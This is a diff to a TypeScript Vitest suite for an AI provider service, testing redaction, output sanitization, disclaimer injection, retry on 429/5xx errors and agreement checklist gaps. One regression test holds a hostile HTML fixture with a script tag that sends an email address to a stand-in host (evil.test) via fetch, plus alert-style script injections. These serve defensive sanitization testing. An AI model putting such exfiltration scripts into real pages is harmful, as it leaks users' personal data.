@@ -1,6 +1,5 @@
 import { describe, it, expect, beforeEach, afterEach } from 'vitest';
 import {
-  AiProviderError,
   FakeProvider,
   GeminiProvider,
 } from '../../src/services/ai/provider.js';
@@ -84,7 +83,7 @@ describe('Phase 9B — AI Provider, Redaction, Output Sanitization, Resilience &
     // External AbortSignal disconnect
     const ac = new AbortController();
     fake.queueBehavior({ type: 'response', text: '{}', delayMs: 300 });
-    setTimeout(() => ac.abort(new Error('Client gone')), 20);
+    queueMicrotask(() => ac.abort(new Error('Client gone')));
     await expect(
       fake.generate({
         system: 'MODE:chat',
@@ -250,5 +249,109 @@ describe('Phase 9B — AI Provider, Redaction, Output Sanitization, Resilience &
 
     expect(sanitizeTitleText('<b>NDA</b> <script>x</script>\nReview for 2026', 30)).toContain('NDA Review for 2026');
     expect(stripHtmlToText('<p>Hello &amp; Welcome</p>')).toBe('Hello & Welcome');
+  });
+
+  it('strips HTML <script> and <style> block inner contents during redaction (commit b615c45 regression test)', () => {
+    const hostile =
+      '<style>.hidden{color:red;}</style><script>fetch("https://evil.test?e=leaked@example.com")</script><p>Standard notice for jane@acme.com.</p>';
+    const redacted = redactText(hostile);
+    expect(redacted.redactedText).not.toContain('hidden');
+    expect(redacted.redactedText).not.toContain('fetch(');
+    expect(redacted.redactedText).not.toContain('steal');
+    expect(redacted.redactedText).not.toContain('jane@acme.com');
+    expect(redacted.redactedText).toContain('Standard notice for [REDACTED_EMAIL].');
+    expect(sanitizeTitleText('NDA <style>body{display:none}</style><script>alert(9)</script> Clause')).toBe('NDA Clause');
+  });
+
+  it('injects immutable server disclaimer even when model completely omits disclaimer field', () => {
+    const omittedOutput = JSON.stringify({
+      mode: 'draft-clause',
+      title: 'Notices',
+      clauseText: 'All notices shall be in writing.',
+      explanation: 'Standard written notice clause.',
+      cautions: [],
+    });
+    const parsed = parseAndSanitizeModeOutput('draft-clause', omittedOutput);
+    expect(parsed.disclaimer).toBe(AI_LEGAL_DISCLAIMER);
+  });
+
+  it('retries once with backoff on retryable 429/5xx/timeout errors and never retries non-retryable 4xx errors', async () => {
+    const fake = new FakeProvider();
+    aiService.setProviderForTests(fake);
+    const callResilience = (aiService as any).callWithResilience.bind(aiService);
+
+    for (const [status, code] of [
+      [429, 'AI_UPSTREAM_RATE_LIMITED'],
+      [503, 'AI_UPSTREAM_UNAVAILABLE'],
+      [504, 'AI_TIMEOUT'],
+    ] as const) {
+      fake.reset();
+      fake.queueBehavior(
+        { type: 'error', statusCode: status, code, message: `Transient ${status}`, retryable: true },
+        { type: 'response', text: JSON.stringify({ mode: 'chat', reply: `Recovered after ${status}`, followUpQuestions: [] }) },
+      );
+      const res = await callResilience(fake, {
+        system: 'MODE:chat',
+        messages: [{ role: 'user', text: 'hello' }],
+        maxOutputTokens: 100,
+        temperature: 0.2,
+        timeoutMs: 500,
+      });
+      expect(fake.capturedRequests).toHaveLength(2);
+      expect(JSON.parse(res.text).reply).toBe(`Recovered after ${status}`);
+    }
+
+    // Non-retryable 4xx stops immediately after 1 attempt
+    fake.reset();
+    fake.queueBehavior({
+      type: 'error',
+      statusCode: 400,
+      code: 'AI_INVALID_REQUEST',
+      message: 'Malformed upstream request',
+      retryable: false,
+    });
+    await expect(
+      callResilience(fake, {
+        system: 'MODE:chat',
+        messages: [{ role: 'user', text: 'bad' }],
+        maxOutputTokens: 100,
+        temperature: 0.2,
+        timeoutMs: 500,
+      }),
+    ).rejects.toMatchObject({ statusCode: 400, code: 'AI_INVALID_REQUEST' });
+    expect(fake.capturedRequests).toHaveLength(1);
+  });
+
+  it('computes deterministic checklist gaps for every one of the 9 default categories', async () => {
+    const slugs = Object.keys(DEFAULT_CATEGORY_CHECKLISTS);
+    expect(slugs).toHaveLength(9);
+
+    for (const slug of slugs) {
+      const cat = await prisma.agreementCategory.findFirst({ where: { slug, organizationId: null } });
+      expect(cat).not.toBeNull();
+
+      // Empty clauses -> every expected checklist item is flagged as missing
+      const emptyEval = await evaluateCategoryChecklist({
+        categoryId: cat!.id,
+        categorySlug: slug,
+        categoryName: cat!.name,
+        clauses: [],
+      });
+      expect(emptyEval.hasChecklist).toBe(true);
+      expect(emptyEval.missingSections.length).toBe(DEFAULT_CATEGORY_CHECKLISTS[slug].length);
+
+      // Clauses matching each expected item's first keyword -> 0 missing sections
+      const fullClauses = DEFAULT_CATEGORY_CHECKLISTS[slug].map((spec) => ({
+        title: spec.label,
+        content: `Agreement text explicitly addresses ${spec.keywords[0]}.`,
+      }));
+      const fullEval = await evaluateCategoryChecklist({
+        categoryId: cat!.id,
+        categorySlug: slug,
+        categoryName: cat!.name,
+        clauses: fullClauses,
+      });
+      expect(fullEval.missingSections).toHaveLength(0);
+    }
   });
 });
